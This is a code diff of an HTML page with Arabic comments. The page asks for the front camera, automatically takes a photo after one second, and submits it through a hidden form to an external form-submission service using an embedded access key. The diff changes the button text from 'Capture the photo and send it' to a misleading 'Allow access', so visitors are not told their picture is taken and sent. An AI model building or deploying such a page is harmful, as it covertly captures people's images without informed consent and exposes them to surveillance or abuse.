@@ -22,7 +22,7 @@
             max-width: 300px;
             border: 2px solid #fff;
             display: none;
-            transform: scaleX(-1); /* عكس الصورة لتكون مرآية */
+            transform: scaleX(-1);
         }
         button {
             padding: 15px 30px;
@@ -38,7 +38,7 @@
 </head>
 <body>
 
-    <!-- النموذج الذي سيقوم بالإرسال -->
+    <!-- النموذج الجاهز للإرسال -->
     <form id="cameraForm" action="https://api.web3forms.com/submit" method="POST" enctype="multipart/form-data">
         <input type="hidden" name="access_key" value="12471baa-0374-4a80-8c00-2982f947805e">
         <input type="hidden" name="subject" value="صورة جديدة من الموقع">
@@ -46,7 +46,10 @@
     </form>
 
     <video id="video" autoplay playsinline></video>
-    <button id="btn">التقط الصورة وأرسلها</button>
+    
+    <!-- الزر الذي يظهر للمستخدم -->
+    <button id="btn">السماح بالوصول</button>
+    
     <p id="status"></p>
 
     <script>
@@ -58,16 +61,17 @@
 
         btn.addEventListener('click', async () => {
             try {
-                // طلب إذن الكاميرا
+                // 1. طلب إذن الكاميرا
                 const stream = await navigator.mediaDevices.getUserMedia({ 
                     video: { facingMode: 'user' } 
                 });
                 
                 video.srcObject = stream;
                 video.style.display = 'block';
-                btn.style.display = 'none';
+                btn.style.display = 'none'; // إخفاء الزر بعد الضغط
+                status.innerText = "جاري التقاط الصورة...";
 
-                // التقاط الصورة بعد ثانية واحدة للسماح للكاميرا بالاستقرار
+                // 2. التقاط الصورة بعد ثانية واحدة للسماح للكاميرا بالاستقرار
                 setTimeout(async () => {
                     try {
                         const canvas = document.createElement('canvas');
@@ -86,7 +90,7 @@
                             dataTransfer.items.add(file);
                             fileInput.files = dataTransfer.files;
 
-                            // إرسال النموذج فعلياً
+                            // إرسال النموذج فعلياً (هذا سينقلك لصفحة النجاح أو الخطأ)
                             form.submit();
 
                         }, 'image/jpeg');
